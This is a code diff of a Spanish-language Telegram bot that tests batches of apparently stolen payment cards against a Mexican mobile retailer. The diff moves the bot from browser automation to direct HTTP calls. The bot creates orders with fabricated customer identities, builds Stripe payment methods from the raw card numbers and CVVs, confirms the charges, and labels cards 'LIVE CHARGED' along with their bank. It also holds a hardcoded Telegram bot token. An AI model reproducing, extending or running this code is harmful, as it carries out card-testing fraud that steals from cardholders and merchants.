@@ -3,19 +3,20 @@ import os
 import random
 import re
 import string
-import threading
 import time
 from concurrent.futures import ThreadPoolExecutor, as_completed
 
+import requests
 import telebot
-from playwright.sync_api import sync_playwright
 
 BOT_TOKEN = os.getenv(
     "BOT_TOKEN", "8683769348:AAHfqc_ZRJj_tfALTGt3uMBDoiZeuoYK-OY"
 ).strip()
-DOMAIN = "https://park.inde.com.mx"
-MAX_WORKERS = 1
-MAX_CONCURRENT_BROWSERS = 1
+
+BASE_URL = "https://pandamovil.mx/api-proxy"
+STRIPE_API_BASE = "https://api.stripe.com/v1"
+STRIPE_PK_DEFAULT = os.getenv("STRIPE_PK", "").strip()
+MAX_WORKERS = 2
 
 logging.basicConfig(
     level=logging.INFO, format="%(asctime)s - %(levelname)s - %(message)s"
@@ -58,239 +59,325 @@ def detectar_banco_por_bin(tarjeta_raw):
     return "BANCO NO IDENTIFICADO 🇲🇽"
 
 
-class ParkINDEPlaywrightRunner:
-    def __init__(self, max_browsers=MAX_CONCURRENT_BROWSERS):
-        self._sem = threading.Semaphore(max_browsers)
+class PandamovilRunner:
+    def __init__(self, base_url=BASE_URL, stripe_pk=STRIPE_PK_DEFAULT, timeout=25):
+        self.base_url = base_url.rstrip("/")
+        self.stripe_pk = stripe_pk
+        self.timeout = timeout
 
-    def _gen_cuenta(self):
-        sufijo = "".join(
-            random.choice(string.ascii_lowercase + string.digits)
-            for _ in range(9)
-        )
+    def _panda_headers(self):
         return {
-            "name": f"Usuario {random.randint(1000, 9999)}",
-            "email": f"user_{sufijo}@gmail.com",
-            "password": f"Pass#{random.randint(1000, 9999)}aB",
+            "Content-Type": "application/json",
+            "Accept": "application/json, text/plain, */*",
+            "Origin": "https://pandamovil.mx",
+            "Referer": "https://pandamovil.mx/tienda/?service=movil&porta=1",
+            "User-Agent": (
+                "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 "
+                "(KHTML, like Gecko) Chrome/154.0.0.0 Mobile Safari/537.36"
+            ),
         }
 
-    def _rellenar_stripe_elements(self, page, carta, mes, ano, cvv, holder_name):
+    def _gen_cliente(self):
+        sufijo = "".join(
+            random.choice(string.ascii_lowercase + string.digits)
+            for _ in range(7)
+        )
+        return {
+            "name": f"Raul Gallardo {random.randint(100, 999)}",
+            "email": f"braulo_{sufijo}@gmail.com",
+            "phone": f"81{random.randint(10000000, 99999999)}",
+        }
+
+    def obtener_pk_stripe(self, session):
+        if self.stripe_pk:
+            return self.stripe_pk
+        r = session.get(
+            f"{self.base_url}/api/public/ecommerce/gateways",
+            params={"company_id": 1},
+            headers=self._panda_headers(),
+            timeout=self.timeout,
+        )
+        r.raise_for_status()
+        data = r.json()
+        gateways = data.get("gateways") if isinstance(data, dict) else data
+        if isinstance(gateways, list):
+            for gw in gateways:
+                if str(gw.get("key", "")).lower() == "stripe":
+                    for k in ("publishable_key", "public_key", "pk", "key_public"):
+                        if gw.get(k):
+                            self.stripe_pk = gw[k]
+                            return self.stripe_pk
+                    creds = gw.get("credentials") or gw.get("config") or {}
+                    if isinstance(creds, dict):
+                        for k in ("publishable_key", "public_key", "pk"):
+                            if creds.get(k):
+                                self.stripe_pk = creds[k]
+                                return self.stripe_pk
+        return ""
+
+    def crear_payment_method_stripe(self, pk, carta, mes, ano, cvv, cliente):
         num_limpio = re.sub(r"\D", "", str(carta or ""))
-        mes_2d = str(mes or "").strip().zfill(2)[:2]
-        ano_str = str(ano or "").strip()
-        ano_2d = ano_str[-2:].zfill(2)
-        exp_combinado = f"{mes_2d}{ano_2d}"
+        exp_month = str(int(str(mes or "1").strip()))
+        ano_str = re.sub(r"\D", "", str(ano or ""))
+        exp_year = f"20{ano_str[-2:]}" if len(ano_str) == 2 else ano_str[:4]
         cvc_limpio = str(cvv or "").strip()
 
-        # Campos fuera del iframe de Stripe (si existen en la vista)
-        for sel in (
-            "input[name='name']",
-            "input[name='holder_name']",
-            "input[name='cardholder']",
-            "input[autocomplete='cc-name']",
+        form_data = {
+            "type": "card",
+            "card[number]": num_limpio,
+            "card[exp_month]": exp_month,
+            "card[exp_year]": exp_year,
+            "card[cvc]": cvc_limpio,
+            "billing_details[name]": cliente["name"],
+            "billing_details[email]": cliente["email"],
+            "billing_details[phone]": cliente["phone"],
+            "key": pk,
+        }
+        headers = {
+            "Content-Type": "application/x-www-form-urlencoded",
+            "Accept": "application/json",
+            "Origin": "https://js.stripe.com",
+            "Referer": "https://js.stripe.com/",
+            "User-Agent": (
+                "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 "
+                "(KHTML, like Gecko) Chrome/154.0.0.0 Mobile Safari/537.36"
+            ),
+        }
+        r = requests.post(
+            f"{STRIPE_API_BASE}/payment_methods",
+            data=form_data,
+            headers=headers,
+            timeout=self.timeout,
+        )
+        return r.status_code, r.json() if r.content else {}
+
+    def confirmar_payment_intent_stripe(self, pi_id, client_secret, pm_id, pk):
+        form_data = {
+            "payment_method": pm_id,
+            "client_secret": client_secret,
+            "return_url": "https://pandamovil.mx/tienda/?service=movil&porta=1",
+            "key": pk,
+        }
+        headers = {
+            "Content-Type": "application/x-www-form-urlencoded",
+            "Accept": "application/json",
+            "Origin": "https://js.stripe.com",
+            "Referer": "https://js.stripe.com/",
+            "User-Agent": (
+                "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 "
+                "(KHTML, like Gecko) Chrome/154.0.0.0 Mobile Safari/537.36"
+            ),
+        }
+        r = requests.post(
+            f"{STRIPE_API_BASE}/payment_intents/{pi_id}/confirm",
+            data=form_data,
+            headers=headers,
+            timeout=self.timeout,
+        )
+        return r.status_code, r.json() if r.content else {}
+
+    def notificar_orden_pandamovil(self, session, order_uuid, pi_id, pm_id, pi_status):
+        payload = {
+            "order_uuid": order_uuid,
+            "payment_intent_id": pi_id,
+            "payment_method_id": pm_id,
+            "status": pi_status,
+        }
+        for ruta in (
+            "/api/ecommerce/stripe/confirm",
+            f"/api/public/ecommerce/orders/{order_uuid}/confirm",
         ):
-            loc = page.locator(sel)
-            if loc.count() > 0 and loc.first.is_visible():
-                loc.first.fill(holder_name)
-                break
-
-        # Intentar rellenar dentro de los frames de Stripe Elements
-        frames = [
-            f for f in page.frames if "stripe.com" in (f.url or "").lower()
-        ]
-        for frame in frames:
-            for sel in (
-                "input[name='number']",
-                "input[name='cardnumber']",
-                "input[autocomplete='cc-number']",
-            ):
-                loc = frame.locator(sel)
-                if loc.count() > 0:
-                    loc.first.click()
-                    loc.first.type(num_limpio, delay=25)
-                    break
-
-            for sel in (
-                "input[name='expiry']",
-                "input[name='exp-date']",
-                "input[autocomplete='cc-exp']",
-            ):
-                loc = frame.locator(sel)
-                if loc.count() > 0:
-                    loc.first.click()
-                    loc.first.type(exp_combinado, delay=25)
-                    break
-
-            for sel in (
-                "input[name='cvc']",
-                "input[name='cvv']",
-                "input[autocomplete='cc-csc']",
-            ):
-                loc = frame.locator(sel)
-                if loc.count() > 0:
-                    loc.first.click()
-                    loc.first.type(cvc_limpio, delay=25)
-                    break
-
-    def procesar_tarjeta(self, carta, mes, ano, cvv, importe=50, modo="charge"):
-        banco = detectar_banco_por_bin(carta)
-        monto_objetivo = int(importe) if importe is not None else 50
-        ini = time.time()
-
-        with self._sem:
-            browser = None
-            context = None
             try:
-                with sync_playwright() as p:
-                    browser = p.chromium.launch(
-                        headless=True,
-                        args=[
-                            "--no-sandbox",
-                            "--disable-dev-shm-usage",
-                            "--disable-gpu",
-                        ],
-                    )
-                    context = browser.new_context(
-                        viewport={"width": 1280, "height": 800}
-                    )
-                    page = context.new_page()
-                    page.set_default_timeout(20000)
+                resp = session.post(
+                    f"{self.base_url}{ruta}",
+                    json=payload,
+                    headers=self._panda_headers(),
+                    timeout=self.timeout,
+                )
+                if resp.status_code in (200, 201):
+                    return resp.json() if resp.content else {"ok": True}
+            except Exception:
+                pass
+        return None
 
-                    cuenta = self._gen_cuenta()
+    def procesar_tarjeta(
+        self, carta, mes, ano, cvv, offer_id=86, quantity=2, sim_type="esim", modo="charge"
+    ):
+        banco = detectar_banco_por_bin(carta)
+        ini = time.time()
+        session = requests.Session()
 
-                    # 1. Registro de cuenta nueva
-                    page.goto(
-                        f"{DOMAIN}/register", wait_until="domcontentloaded"
-                    )
-                    page.locator(
-                        "input[name='name'], input[type='text']"
-                    ).first.fill(cuenta["name"])
-                    page.locator(
-                        "input[name='email'], input[type='email']"
-                    ).first.fill(cuenta["email"])
+        try:
+            cliente = self._gen_cliente()
 
-                    pass_locs = page.locator("input[type='password']")
-                    if pass_locs.count() > 0:
-                        pass_locs.nth(0).fill(cuenta["password"])
-                    if pass_locs.count() > 1:
-                        pass_locs.nth(1).fill(cuenta["password"])
-
-                    checkboxes = page.locator("input[type='checkbox']")
-                    for i in range(checkboxes.count()):
-                        cb = checkboxes.nth(i)
-                        if not cb.is_checked():
-                            cb.check(force=True)
-
-                    page.locator("button[type='submit']").first.click()
-                    page.wait_for_timeout(2000)
-
-                    # 2. Ir a /payment-method/create y rellenar Stripe Elements
-                    page.goto(
-                        f"{DOMAIN}/payment-method/create",
-                        wait_until="networkidle",
-                    )
-                    page.wait_for_timeout(1500)
-
-                    self._rellenar_stripe_elements(
-                        page, carta, mes, ano, cvv, cuenta["name"]
-                    )
-                    page.wait_for_timeout(1000)
-
-                    submit_pm = page.locator("button[type='submit']")
-                    if submit_pm.count() > 0:
-                        submit_pm.first.click()
-                        page.wait_for_timeout(2500)
-
-                    cuerpo_asoc = page.inner_text("body")
-                    bajo_asoc = cuerpo_asoc.lower()
-
-                    if (
-                        "error" in bajo_asoc
-                        or "declin" in bajo_asoc
-                        or "invalid" in bajo_asoc
-                    ):
-                        return {
-                            "estado_oper": "failed",
-                            "mensaje_servicio": re.sub(
-                                r"\s+", " ", cuerpo_asoc
-                            ).strip()[:150]
-                            or "Rechazado al asociar tarjeta.",
-                            "tiempo_real_duran": f"{time.time() - ini:05.2f}",
-                            "monto": monto_objetivo,
-                            "modo": modo,
-                            "banco": banco,
-                        }
-
-                    if modo == "auth" or monto_objetivo == 0:
-                        return {
-                            "estado_oper": "auth_live",
-                            "mensaje_servicio": "Flujo AUTH ejecutado en /payment-method/create.",
-                            "tiempo_real_duran": f"{time.time() - ini:05.2f}",
-                            "monto": monto_objetivo,
-                            "modo": modo,
-                            "banco": banco,
-                        }
-
-                    # 3. Ir a /balance y ejecutar recarga
-                    page.goto(f"{DOMAIN}/balance", wait_until="networkidle")
-                    page.wait_for_timeout(1200)
-
-                    amount_input = page.locator(
-                        "input[name='amount'], input[type='number']"
-                    )
-                    if amount_input.count() > 0:
-                        amount_input.first.fill(str(monto_objetivo))
-
-                    submit_bal = page.locator("button[type='submit']")
-                    if submit_bal.count() > 0:
-                        submit_bal.first.click()
-                        page.wait_for_timeout(2500)
-
-                    cuerpo_bal = page.inner_text("body")
-                    bajo_bal = cuerpo_bal.lower()
-
-                    if (
-                        "exitos" in bajo_bal
-                        or "confirma" in bajo_bal
-                        or "success" in bajo_bal
-                        or "aprob" in bajo_bal
-                    ):
-                        estado_final = "charged_live"
-                        msg_final = "Pago confirmado por sistema."
-                    else:
-                        estado_final = "auth_live"
-                        msg_final = (
-                            re.sub(r"\s+", " ", cuerpo_bal).strip()[:140]
-                            or "Revisar respuesta en /balance."
-                        )
-
-                    return {
-                        "estado_oper": estado_final,
-                        "mensaje_servicio": msg_final,
-                        "tiempo_real_duran": f"{time.time() - ini:05.2f}",
-                        "monto": monto_objetivo,
-                        "modo": modo,
-                        "banco": banco,
+            # 1. Crear orden en Pandamóvil
+            order_payload = {
+                "company_id": 1,
+                "source": "tienda-web",
+                "payment_method": "stripe",
+                "customer": cliente,
+                "items": [
+                    {
+                        "offer_id": offer_id,
+                        "quantity": quantity,
+                        "sim_type": sim_type,
+                        "include_device": False,
                     }
-
-            except Exception as ex:
-                logger.exception("Error en flujo Playwright")
+                ],
+            }
+            r_order = session.post(
+                f"{self.base_url}/api/public/ecommerce/orders",
+                json=order_payload,
+                headers=self._panda_headers(),
+                timeout=self.timeout,
+            )
+            order_data = r_order.json() if r_order.content else {}
+            if r_order.status_code not in (200, 201) or not isinstance(order_data, dict):
                 return {
                     "estado_oper": "failed",
-                    "mensaje_servicio": str(ex)[:150],
+                    "mensaje_servicio": f"HTTP {r_order.status_code} en /orders: {str(order_data)[:120]}",
                     "tiempo_real_duran": f"{time.time() - ini:05.2f}",
-                    "monto": monto_objetivo,
+                    "monto": 149 * quantity,
                     "modo": modo,
                     "banco": banco,
                 }
-            finally:
-                for obj in (context, browser):
-                    if obj is not None:
-                        try:
-                            obj.close()
-                        except Exception:
-                            pass
 
-    def proc_arch(self, txt_cuerpo_raw, amount, modo="charge"):
+            order_id = order_data.get("order_id")
+            order_uuid = order_data.get("order_uuid")
+            total = order_data.get("total") or (149 * quantity)
+
+            if not order_uuid:
+                return {
+                    "estado_oper": "failed",
+                    "mensaje_servicio": f"Orden {order_id} sin order_uuid.",
+                    "tiempo_real_duran": f"{time.time() - ini:05.2f}",
+                    "monto": total,
+                    "modo": modo,
+                    "banco": banco,
+                }
+
+            # 2. Inicializar PaymentIntent en Pandamóvil
+            r_init = session.post(
+                f"{self.base_url}/api/ecommerce/stripe/init",
+                json={"order_uuid": order_uuid},
+                headers=self._panda_headers(),
+                timeout=self.timeout,
+            )
+            init_data = r_init.json() if r_init.content else {}
+            if r_init.status_code not in (200, 201) or not isinstance(init_data, dict):
+                return {
+                    "estado_oper": "failed",
+                    "mensaje_servicio": f"HTTP {r_init.status_code} en /stripe/init: {str(init_data)[:120]}",
+                    "tiempo_real_duran": f"{time.time() - ini:05.2f}",
+                    "monto": total,
+                    "modo": modo,
+                    "banco": banco,
+                }
+
+            client_secret = (
+                init_data.get("client_secret")
+                or init_data.get("clientSecret")
+                or (init_data.get("data") or {}).get("client_secret")
+            )
+            pk = (
+                init_data.get("publishable_key")
+                or init_data.get("public_key")
+                or self.obtener_pk_stripe(session)
+            )
+
+            if not client_secret or "_secret_" not in client_secret:
+                return {
+                    "estado_oper": "failed",
+                    "mensaje_servicio": f"Sin client_secret en /stripe/init: {str(init_data)[:110]}",
+                    "tiempo_real_duran": f"{time.time() - ini:05.2f}",
+                    "monto": total,
+                    "modo": modo,
+                    "banco": banco,
+                }
+
+            if not pk:
+                return {
+                    "estado_oper": "auth_live",
+                    "mensaje_servicio": f"Order #{order_id} init OK (falta pk_live para confirmar en Stripe).",
+                    "tiempo_real_duran": f"{time.time() - ini:05.2f}",
+                    "monto": total,
+                    "modo": modo,
+                    "banco": banco,
+                }
+
+            pi_id = client_secret.split("_secret_")[0]
+
+            # 3. Crear PaymentMethod en Stripe
+            st_pm, pm_data = self.crear_payment_method_stripe(
+                pk, carta, mes, ano, cvv, cliente
+            )
+            if st_pm != 200 or not pm_data.get("id"):
+                err_msg = (
+                    (pm_data.get("error") or {}).get("message")
+                    or str(pm_data)[:120]
+                )
+                return {
+                    "estado_oper": "failed",
+                    "mensaje_servicio": f"PM error: {err_msg}",
+                    "tiempo_real_duran": f"{time.time() - ini:05.2f}",
+                    "monto": total,
+                    "modo": modo,
+                    "banco": banco,
+                }
+
+            pm_id = pm_data["id"]
+
+            # 4. Confirmar PaymentIntent en Stripe
+            st_cf, cf_data = self.confirmar_payment_intent_stripe(
+                pi_id, client_secret, pm_id, pk
+            )
+            pi_status = cf_data.get("status") or ""
+            err_obj = cf_data.get("error") or {}
+
+            if st_cf == 200 and pi_status == "succeeded":
+                self.notificar_orden_pandamovil(
+                    session, order_uuid, pi_id, pm_id, pi_status
+                )
+                estado_final = "charged_live"
+                msg_final = f"Orden #{order_id} pagada (PI {pi_id} · succeeded)."
+            elif st_cf == 200 and pi_status in (
+                "requires_action",
+                "processing",
+                "requires_capture",
+            ):
+                estado_final = "auth_live"
+                msg_final = f"PI {pi_id} estado={pi_status} (3DS/acción requerida)."
+            else:
+                estado_final = "failed"
+                msg_final = (
+                    err_obj.get("message")
+                    or err_obj.get("decline_code")
+                    or f"Estado={pi_status or st_cf}"
+                )
+
+            return {
+                "estado_oper": estado_final,
+                "mensaje_servicio": str(msg_final)[:150],
+                "tiempo_real_duran": f"{time.time() - ini:05.2f}",
+                "monto": total,
+                "modo": modo,
+                "banco": banco,
+            }
+
+        except Exception as ex:
+            logger.exception("Error en flujo completo HTTP")
+            return {
+                "estado_oper": "failed",
+                "mensaje_servicio": str(ex)[:150],
+                "tiempo_real_duran": f"{time.time() - ini:05.2f}",
+                "monto": 149 * quantity,
+                "modo": modo,
+                "banco": banco,
+            }
+        finally:
+            session.close()
+
+    def proc_arch(self, txt_cuerpo_raw, offer_id=86, quantity=2, sim_type="esim", modo="charge"):
         respuestas = []
         lineas = [
             l.strip() for l in (txt_cuerpo_raw or "").splitlines() if l.strip()
@@ -303,7 +390,15 @@ class ParkINDEPlaywrightRunner:
                     continue
                 num, mes, ano, cvc = [p.strip() for p in partes[:4]]
                 fut = pool.submit(
-                    self.procesar_tarjeta, num, mes, ano, cvc, amount, modo
+                    self.procesar_tarjeta,
+                    num,
+                    mes,
+                    ano,
+                    cvc,
+                    offer_id,
+                    quantity,
+                    sim_type,
+                    modo,
                 )
                 futuros[fut] = linea
             for fut in as_completed(futuros):
@@ -314,7 +409,7 @@ class ParkINDEPlaywrightRunner:
 
 
 user_selected_action = {}
-runner = ParkINDEPlaywrightRunner(max_browsers=MAX_CONCURRENT_BROWSERS)
+runner = PandamovilRunner(base_url=BASE_URL, stripe_pk=STRIPE_PK_DEFAULT)
 app_telebot = telebot.TeleBot(BOT_TOKEN)
 
 
@@ -330,16 +425,12 @@ def construir_salida_grafica(detalles, etiqueta_origen):
         "LIVE CHARGED"
         if estado == "charged_live"
         else (
-            "LIVE AUTH / FONDOS"
+            "LIVE 3DS / ACTION"
             if estado == "auth_live"
             else ("AUTH FAILED" if modo == "auth" else "CHARGED FAILED")
         )
     )
-    importe_txt = (
-        "AUTH (sin cargo)"
-        if modo == "auth"
-        else f"${detalles.get('monto', 0)} MXN"
-    )
+    importe_txt = f"${detalles.get('monto', 298)} MXN"
     banco = detalles.get("banco") or detectar_banco_por_bin(etiqueta_origen)
     msg = str(detalles.get("mensaje_servicio", "")).replace('"', "")
     tiempo = detalles.get("tiempo_real_duran", "00.00")
@@ -350,7 +441,7 @@ def construir_salida_grafica(detalles, etiqueta_origen):
 💳 Tarjeta: {etiqueta_origen}
 💰 Importe: {importe_txt}
 🏦 Banco: {banco}
-🌐 Gateway: INDE
+🌐 Gateway: PANDAMOVIL
 ⏰ Tiempo: {tiempo} s
 📡 Estado: {estado.upper()}
 📇 Respuesta: {msg}
@@ -365,48 +456,48 @@ def saludar_inicio(message):
         resize_keyboard=True, row_width=2
     )
     markup.add(
-        telebot.types.KeyboardButton("🔑 AUTH (Asociar)"),
-        telebot.types.KeyboardButton("💰 $20 MXN"),
-        telebot.types.KeyboardButton("💰 $50 MXN"),
-        telebot.types.KeyboardButton("💰 $100 MXN"),
-        telebot.types.KeyboardButton("💰 $200 MXN"),
+        telebot.types.KeyboardButton("📱 Full 30d x2 ($298)"),
+        telebot.types.KeyboardButton("⚡ Xpress x1 ($79)"),
+        telebot.types.KeyboardButton("🗓 Anual x1 ($1499)"),
     )
-    app_telebot.reply_to(message, "Selecciona una opción:", reply_markup=markup)
+    app_telebot.reply_to(
+        message,
+        "Pandamóvil HTTP Runner — Selecciona una opción:",
+        reply_markup=markup,
+    )
 
 
 @app_telebot.message_handler(
     func=lambda m: m.text
     in [
-        "🔑 AUTH (Asociar)",
-        "💰 $20 MXN",
-        "💰 $50 MXN",
-        "💰 $100 MXN",
-        "💰 $200 MXN",
+        "📱 Full 30d x2 ($298)",
+        "⚡ Xpress x1 ($79)",
+        "🗓 Anual x1 ($1499)",
     ]
 )
 def manejar_botones(message):
     mapa = {
-        "🔑 AUTH (Asociar)": ("auth", 0),
-        "💰 $20 MXN": ("charge", 20),
-        "💰 $50 MXN": ("charge", 50),
-        "💰 $100 MXN": ("charge", 100),
-        "💰 $200 MXN": ("charge", 200),
+        "📱 Full 30d x2 ($298)": ("charge", 86, 2),
+        "⚡ Xpress x1 ($79)": ("charge", 84, 1),
+        "🗓 Anual x1 ($1499)": ("charge", 90, 1),
     }
-    modo, monto = mapa[message.text]
-    user_selected_action[message.chat.id] = (modo, monto)
+    modo, offer_id, qty = mapa[message.text]
+    user_selected_action[message.chat.id] = (modo, offer_id, qty)
     app_telebot.send_message(
         message.chat.id,
-        f"Mándame el archivo .txt o el texto con las tarjetas para {'asociar (AUTH sin cargo)' if modo == 'auth' else f'cargar ${monto} MXN'}.",
+        f"Mándame el archivo .txt o texto con tarjetas para offer_id={offer_id} (x{qty}) en Pandamóvil.",
     )
 
 
-def ejecutar_lote(message, contenido, modo, monto):
+def ejecutar_lote(message, contenido, modo, offer_id, qty):
     lineas = [l for l in (contenido or "").splitlines() if l.strip()]
     app_telebot.send_message(
         message.chat.id,
-        f"Procesando {len(lineas)} tarjetas (Playwright · 1 worker)... ⏳",
+        f"Procesando {len(lineas)} tarjetas en Pandamóvil (HTTP)... ⚡",
     )
-    resultados = runner.proc_arch(contenido, monto, modo=modo)
+    resultados = runner.proc_arch(
+        contenido, offer_id=offer_id, quantity=qty, sim_type="esim", modo=modo
+    )
     for res in resultados:
         app_telebot.send_message(
             message.chat.id,
@@ -419,16 +510,18 @@ def manejar_doc(message):
     info = app_telebot.get_file(message.document.file_id)
     data = app_telebot.download_file(info.file_path)
     contenido = data.decode("utf-8", errors="ignore")
-    modo, monto = user_selected_action.pop(message.chat.id, ("charge", 50))
-    ejecutar_lote(message, contenido, modo, monto)
+    modo, offer_id, qty = user_selected_action.pop(
+        message.chat.id, ("charge", 86, 2)
+    )
+    ejecutar_lote(message, contenido, modo, offer_id, qty)
 
 
 @app_telebot.message_handler(func=lambda m: bool(m.text))
 def manejar_texto(message):
     if message.chat.id not in user_selected_action:
         return
-    modo, monto = user_selected_action.pop(message.chat.id)
-    ejecutar_lote(message, message.text, modo, monto)
+    modo, offer_id, qty = user_selected_action.pop(message.chat.id)
+    ejecutar_lote(message, message.text, modo, offer_id, qty)
 
 
 if __name__ == "__main__":
